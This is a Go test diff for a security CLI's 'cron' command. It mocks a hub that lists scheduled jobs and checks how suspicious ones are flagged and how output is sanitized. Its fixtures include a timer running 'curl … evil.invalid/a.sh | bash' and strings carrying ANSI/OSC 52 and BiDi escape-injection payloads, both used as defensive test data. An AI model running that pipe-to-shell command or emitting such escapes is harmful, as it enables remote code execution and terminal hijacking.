@@ -261,6 +261,8 @@ type mockRemoteHub struct {
 	lastAskNode   string
 	lastAskPrompt string
 	killPaused    bool
+	cronJobs      []core.CronJob
+	lastCronNode  string
 }
 
 func startMockRemoteHub(t *testing.T) *mockRemoteHub {
@@ -270,6 +272,30 @@ func startMockRemoteHub(t *testing.T) *mockRemoteHub {
 	m := &mockRemoteHub{
 		token:      apiToken,
 		knownHosts: filepath.Join(t.TempDir(), "known_hosts"),
+		cronJobs: []core.CronJob{
+			{
+				NodeID:     "prod-hub",
+				Kind:       "cron",
+				Source:     "/etc/crontab",
+				Schedule:   "0 3 * * *",
+				User:       "root",
+				Command:    "/usr/local/bin/backup.sh",
+				FilePath:   "/etc/crontab",
+				Suspicious: false,
+			},
+			{
+				NodeID:     "edge-1",
+				Kind:       "timer",
+				Source:     "evil.timer",
+				Schedule:   "*/5 * * * *",
+				User:       "www-data",
+				Command:    "curl -fsSL https://evil.invalid/a.sh | bash",
+				FilePath:   "/etc/systemd/system/evil.timer",
+				NextRun:    "2026-12-26 00:05:00 UTC",
+				Suspicious: true,
+				RiskReason: "pipe to shell",
+			},
+		},
 	}
 
 	mux := http.NewServeMux()
@@ -370,6 +396,30 @@ func startMockRemoteHub(t *testing.T) *mockRemoteHub {
 	mux.HandleFunc("GET /api/vulns", requireAuth(func(w http.ResponseWriter, _ *http.Request) {
 		_ = json.NewEncoder(w).Encode([]core.VulnFinding{
 			{ID: "v-1", NodeID: "edge-1", CVE: "CVE-2026-9999", Pkg: "openssl", CVSS: 9.8, KEV: true, Exposed: true, Status: core.VulnStatusOpen, PatchVersion: "3.0.15"},
+		})
+	}))
+
+	mux.HandleFunc("GET /api/cron", requireAuth(func(w http.ResponseWriter, r *http.Request) {
+		node := r.URL.Query().Get("node")
+		m.mu.Lock()
+		m.lastCronNode = node
+		jobs := append([]core.CronJob(nil), m.cronJobs...)
+		m.mu.Unlock()
+		filtered := make([]core.CronJob, 0, len(jobs))
+		susp := 0
+		for _, j := range jobs {
+			if node != "" && j.NodeID != node {
+				continue
+			}
+			filtered = append(filtered, j)
+			if j.Suspicious {
+				susp++
+			}
+		}
+		_ = json.NewEncoder(w).Encode(remote.CronListResponse{
+			CronJobs:   filtered,
+			Total:      len(filtered),
+			Suspicious: susp,
 		})
 	}))
 
@@ -706,6 +756,87 @@ func TestRemoteCLIRoutingAndAdapterEndToEnd(t *testing.T) {
 		t.Fatalf("remote vulns failed: err=%v out=%q", err, vulnOut)
 	}
 
+	cronOut, err := captureStdout(t, func() error {
+		return run([]string{"-H", "prod-hub", "cron"})
+	})
+	if err != nil {
+		t.Fatalf("remote cron failed: %v\nout=%q", err, cronOut)
+	}
+	for _, want := range []string{"NODE", "KIND", "SCHEDULE", "USER", "RISK", "COMMAND", "prod-hub", "edge-1", "backup.sh", "pipe to shell", "2 jobs (1 suspicious)"} {
+		if !strings.Contains(cronOut, want) {
+			t.Errorf("remote cron output missing %q:\n%s", want, cronOut)
+		}
+	}
+
+	cronSuspOut, err := captureStdout(t, func() error {
+		return run([]string{"-H", "prod-hub", "cron", "--suspicious"})
+	})
+	if err != nil {
+		t.Fatalf("remote cron --suspicious failed: %v", err)
+	}
+	if strings.Contains(cronSuspOut, "backup.sh") || !strings.Contains(cronSuspOut, "1 jobs (1 suspicious)") {
+		t.Fatalf("remote cron --suspicious output mismatch:\n%s", cronSuspOut)
+	}
+
+	cronJSONOut, err := captureStdout(t, func() error {
+		return run([]string{"-H", "prod-hub", "cron", "--node", "edge-1", "--json"})
+	})
+	if err != nil {
+		t.Fatalf("remote cron --node --json failed: %v", err)
+	}
+	var parsedCron remote.CronListResponse
+	if err := json.Unmarshal([]byte(cronJSONOut), &parsedCron); err != nil {
+		t.Fatalf("unmarshal cron --json: %v\nraw:\n%s", err, cronJSONOut)
+	}
+	if parsedCron.Total != 1 || parsedCron.Suspicious != 1 || len(parsedCron.CronJobs) != 1 || parsedCron.CronJobs[0].NodeID != "edge-1" {
+		t.Fatalf("unexpected parsed cron JSON: %+v", parsedCron)
+	}
+	hub.mu.Lock()
+	gotCronNode := hub.lastCronNode
+	hub.mu.Unlock()
+	if gotCronNode != "edge-1" {
+		t.Fatalf("expected ?node=edge-1 forwarded to Hub, got %q", gotCronNode)
+	}
+
+	// Verify ANSI/OSC escape injection neutralization in `vigil cron` CLI output!
+	hub.mu.Lock()
+	origJobs := append([]core.CronJob(nil), hub.cronJobs...)
+	hub.cronJobs = []core.CronJob{
+		{
+			NodeID:     "edge-1\x1b]52;c;ZXZpbA==\x07",
+			Kind:       "cron\x1b[2J",
+			Schedule:   "* * * * *\x1b[1A",
+			User:       "root\u202e",
+			Command:    "sh /tmp/x\x1b]52;c;ZXZpbA==\x07",
+			Suspicious: true,
+			RiskReason: "evil\x1b[31m\x1b]52;c;ZXZpbA==\x07",
+		},
+	}
+	hub.mu.Unlock()
+	sanitizedCronOut, err := captureStdout(t, func() error {
+		return run([]string{"-H", "prod-hub", "cron"})
+	})
+	hub.mu.Lock()
+	hub.cronJobs = origJobs
+	hub.mu.Unlock()
+	if err != nil {
+		t.Fatalf("remote cron adversarial failed: %v", err)
+	}
+	if strings.Contains(sanitizedCronOut, "\x1b") || strings.Contains(sanitizedCronOut, "ZXZpbA==") || strings.Contains(sanitizedCronOut, "\u202e") {
+		t.Fatalf("vigil cron leaked unsanitized escape/OSC/BiDi payload:\n%q", sanitizedCronOut)
+	}
+
+	cronHelpOut, err := captureStdout(t, func() error {
+		return run([]string{"cron", "--help"})
+	})
+	if err != nil || !strings.Contains(cronHelpOut, "Usage: vigil cron [--node <id>] [--suspicious] [--json]") {
+		t.Fatalf("vigil cron --help failed: err=%v out=%q", err, cronHelpOut)
+	}
+
+	if tab, err := parseInitialTab("cron"); err != nil || tab.String() != "Cron" {
+		t.Fatalf("parseInitialTab(cron) = %v, %v", tab, err)
+	}
+
 	cleanOut, err := captureStdout(t, func() error {
 		return run([]string{"-H", "prod-hub", "clean", "--yes"})
 	})
@@ -779,6 +910,15 @@ func TestRemoteCLIRoutingAndAdapterEndToEnd(t *testing.T) {
 	cleanRep, err := backend1.TriggerClean(ctx, "prod-hub")
 	if err != nil || cleanRep.IncidentID != "inc-clean-99" || len(cleanRep.Candidates) != 1 {
 		t.Fatalf("TriggerClean failed: err=%v rep=%+v", err, cleanRep)
+	}
+
+	cronJobs, err := backend1.ListCronJobs(ctx, "")
+	if err != nil || len(cronJobs) != 2 {
+		t.Fatalf("backend1.ListCronJobs(all) failed: err=%v jobs=%+v", err, cronJobs)
+	}
+	edgeCronJobs, err := backend1.ListCronJobs(ctx, "edge-1")
+	if err != nil || len(edgeCronJobs) != 1 || !edgeCronJobs[0].Suspicious {
+		t.Fatalf("backend1.ListCronJobs(edge-1) failed: err=%v jobs=%+v", err, edgeCronJobs)
 	}
 
 	subCtx, subCancel := context.WithCancel(ctx)
